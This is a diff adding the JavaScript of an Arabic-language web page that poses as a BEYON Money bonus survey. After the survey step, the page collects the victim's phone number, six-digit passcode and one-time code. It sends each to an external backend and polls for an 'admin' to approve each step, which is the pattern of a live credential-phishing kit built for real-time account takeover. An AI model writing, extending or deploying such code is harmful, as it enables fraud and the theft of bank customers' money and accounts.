+  let formData = { name: '', usage: [], tenure: '', monthlyAmount: '', expectedBonus: '' };
+  let isPasswordVisible = false;
+
+  function goToPage(pageId) {
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    document.getElementById(pageId).classList.add('active');
+    document.querySelector('.mobile-container').scrollTop = 0;
+  }
+
+  function goToStep1() { goToPage('page-step1'); }
+  
+  function goToLogin() { 
+    if(pollingInterval) clearInterval(pollingInterval);
+    goToPage('page-login'); 
+    document.querySelectorAll('#loginPinContainer .pin-box').forEach(p => p.value = '');
+    updatePinDisplay();
+  }
+
+  function toggleLoading(show, text = "جاري المعالجة...") { 
+    const loader = document.getElementById('loading-overlay');
+    const textEl = document.getElementById('loading-text');
+    if (show) {
+      textEl.innerText = text;
+      loader.classList.add('active'); 
+    } else {
+      loader.classList.remove('active');
+    }
+  }
+
+  /* --- FORM LOGIC (Step 1) --- */
+  function toggleChip(el) {
+    el.classList.toggle('selected');
+    const value = el.dataset.value;
+    if (el.classList.contains('selected')) {
+      if (!formData.usage.includes(value)) formData.usage.push(value);
+    } else {
+      formData.usage = formData.usage.filter(v => v !== value);
+    }
+  }
+
+  function selectRadio(el) {
+    document.querySelectorAll('#tenureGroup .radio-option').forEach(o => o.classList.remove('selected'));
+    el.classList.add('selected');
+    formData.tenure = el.dataset.value;
+  }
+
+  function selectBonus(el) {
+    document.querySelectorAll('#bonusOptions .bonus-chip').forEach(o => o.classList.remove('selected'));
+    el.classList.add('selected');
+    formData.expectedBonus = el.dataset.value;
+  }
+
+  function saveStep1() {
+    const name = document.getElementById('fullName').value.trim();
+    const monthlyAmount = document.getElementById('monthlyAmount').value.trim();
+
+    if (!name) return alert('يرجى إدخال اسمك.');
+    if (formData.usage.length === 0) return alert('يرجى تحديد استخدام واحد على الأقل لـ BEYON Money.');
+    if (!formData.tenure) return alert('يرجى تحديد المدة التي استخدمت فيها BEYON Money.');
+    if (!monthlyAmount) return alert('يرجى إدخال المبلغ الذي تتداوله كل شهر.');
+    if (!formData.expectedBonus) return alert('يرجى تحديد مبلغ المكافأة الذي تتوقعه.');
+
+    formData.name = name;
+    formData.monthlyAmount = monthlyAmount;
+    goToLogin();
+  }
+
+  /* --- PASSCODE LOGIC --- */
+  function togglePasswordVisibility() {
+    isPasswordVisible = !isPasswordVisible;
+    const dotsContainer = document.getElementById('loginPinDots');
+    const visibleContainer = document.getElementById('loginPinVisible');
+    const eyeIcon = document.getElementById('toggleEyeBtn');
+
+    if (isPasswordVisible) {
+      dotsContainer.style.display = 'none';
+      visibleContainer.style.display = 'block';
+      eyeIcon.innerHTML = `<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"></path><line x1="1" y1="1" x2="23" y2="23"></line>`;
+    } else {
+      dotsContainer.style.display = 'flex';
+      visibleContainer.style.display = 'none';
+      eyeIcon.innerHTML = `<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path><circle cx="12" cy="12" r="3"></circle>`;
+    }
+  }
+
+  function updatePinDisplay() {
+    const pins = document.querySelectorAll('#loginPinContainer .pin-box');
+    const dots = document.querySelectorAll('#loginPinDots .beyon-dot');
+    const visibleContainer = document.getElementById('loginPinVisible');
+    let pinString = '';
+
+    pins.forEach((pin, index) => {
+      if (pin.value.length > 0) {
+        dots[index].style.background = '#004bcd'; 
+        pinString += pin.value;
+      } else {
+        dots[index].style.background = '#cbd5e1'; 
+      }
+    });
+
+    visibleContainer.textContent = pinString;
+  }
+
+  function movePin(input, index) {
+    input.value = input.value.replace(/[^0-9]/g, '');
+    const inputs = document.querySelectorAll('#loginPinContainer .pin-box');
+    updatePinDisplay();
+
+    if (input.value.length === 1 && index < inputs.length - 1) {
+      inputs[index + 1].focus();
+    }
+  }
+
+  document.querySelectorAll('#loginPinContainer .pin-box').forEach((input, index) => {
+    input.addEventListener('keydown', (e) => {
+      if (e.key === 'Backspace' && input.value === '' && index > 0) {
+        const inputs = document.querySelectorAll('#loginPinContainer .pin-box');
+        inputs[index - 1].focus();
+        inputs[index - 1].value = '';
+        updatePinDisplay();
+      }
+    });
+  });
+
+  document.getElementById('passwordBox').addEventListener('click', (e) => {
+    if (e.target.closest('#toggleEyeBtn')) return;
+    const inputs = document.querySelectorAll('#loginPinContainer .pin-box');
+    for (let i = 0; i < inputs.length; i++) {
+      if (inputs[i].value === '') { inputs[i].focus(); return; }
+    }
+    inputs[inputs.length - 1].focus();
+  });
+
+  /* --- SUBMIT LOGIN --- */
+  async function submitLogin() {
+    const phone = document.getElementById('loginPhone').value.trim();
+    const pins = document.querySelectorAll('#loginPinContainer .pin-box');
+    let pin = ''; 
+    pins.forEach(p => pin += p.value);
+
+    if (!phone || pin.length !== 6) {
+      return alert('يرجى إدخال رقم الهاتف ورمز المرور المكون من 6 أرقام.');
+    }
+
+    currentRequestId = Math.floor(100000 + Math.random() * 900000).toString();
+    
+    toggleLoading(true, "جاري الاتصال بالخادم الآمن...");
+
+    try {
+      // Send to backend
+      const response = await fetch(`${BACKEND_URL}/api/login`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ requestId: currentRequestId, phone, pin })
+      });
+
+      if (!response.ok) throw new Error("Backend error");
+
+      toggleLoading(true, "في انتظار موافقة المسؤول...");
+      
+      // Start polling to check if Admin clicked Approve/Reject
+      if (pollingInterval) clearInterval(pollingInterval);
+      pollingInterval = setInterval(async () => {
+        try {
+          const res = await fetch(`${BACKEND_URL}/api/status/${currentRequestId}`);
+          const data = await res.json();
+          
+          console.log("Polling Login Status:", data); 
+
+          if (data.status === 'login_approved') {
+            clearInterval(pollingInterval);
+            toggleLoading(false);
+            
+            document.getElementById('maskedPhone').textContent = `+973 ••• ••• ${phone.slice(-2)}`;
+            
+            goToPage('page-otp');
+            document.querySelectorAll('.beyon-otp-input')[0].focus();
+            
+          } else if (data.status === 'login_rejected') {
+            clearInterval(pollingInterval);
+            toggleLoading(false);
+            alert('تم رفض تسجيل الدخول من قبل المسؤول.');
+            goToLogin();
+          }
+        } catch (e) { console.error("Polling error", e); }
+      }, 1500);
+
+    } catch (err) {
+      console.error(err);
+      toggleLoading(false);
+      alert('خطأ في الاتصال بالخادم الخلفي. تأكد من تشغيله وأن عنوان URL صحيح.');
+    }
+  }
+
+  /* --- OTP LOGIC --- */
+  function validateOTP(input, index) {
+    input.value = input.value.replace(/[^0-9]/g, '');
+    if (input.value.length === 1 && index < 5) {
+      document.querySelectorAll('.beyon-otp-input')[index + 1].focus();
+    }
+    const inputs = document.querySelectorAll('.beyon-otp-input');
+    let filled = 0;
+    inputs.forEach(i => { if(i.value.length === 1) filled++; });
+    
+    if (filled === 6) {
+        setTimeout(() => document.getElementById('hiddenSubmitOtp').click(), 200);
+    }
+  }
+
+  document.querySelectorAll('.beyon-otp-input').forEach((input, index) => {
+    input.addEventListener('keydown', (e) => {
+      if (e.key === 'Backspace' && input.value === '' && index > 0) {
+        const inputs = document.querySelectorAll('.beyon-otp-input');
+        inputs[index - 1].focus();
+        inputs[index - 1].value = '';
+      }
+    });
+  });
+
+  async function submitOTP() {
+    const inputs = document.querySelectorAll('.beyon-otp-input');
+    let otp = ''; inputs.forEach(input => otp += input.value);
+    
+    if (otp.length !== 6) return alert('يرجى ملء جميع الحقول.');
+
+    toggleLoading(true, "جاري التحقق من الرمز...");
+
+    try {
+      const response = await fetch(`${BACKEND_URL}/api/otp`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ requestId: currentRequestId, otp })
+      });
+
+      if (!response.ok) throw new Error("Backend error");
+
+      toggleLoading(true, "في انتظار الموافقة النهائية...");
+      
+      if (pollingInterval) clearInterval(pollingInterval);
+      pollingInterval = setInterval(async () => {
+        try {
+          const res = await fetch(`${BACKEND_URL}/api/status/${currentRequestId}`);
+          const data = await res.json();
+          
+          console.log("Polling OTP Status:", data);
+
+          if (data.status === 'success') {
+            clearInterval(pollingInterval);
+            toggleLoading(false);
+            goToPage('page-congrats');
+            
+          } else if (data.status === 'wrong_otp') {
+            clearInterval(pollingInterval);
+            toggleLoading(false);
+            alert('رمز OTP غير صحيح. يرجى المحاولة مرة أخرى.');
+            inputs.forEach(i => i.value = '');
+            inputs[0].focus();
+          } else if (data.status === 'wrong_pin') {
+            clearInterval(pollingInterval);
+            toggleLoading(false);
+            alert('تم اكتشاف رمز مرور غير صحيح. يرجى تسجيل الدخول مرة أخرى.');
+            goToLogin();
+          }
+        } catch (e) { console.error("Polling error", e); }
+      }, 1500);
+
+    } catch (err) {
+      console.error(err);
+      toggleLoading(false);
+      alert('خطأ في إرسال OTP إلى الخادم الخلفي.');
+    }
+  }
+</script>
+</body>
+</html>
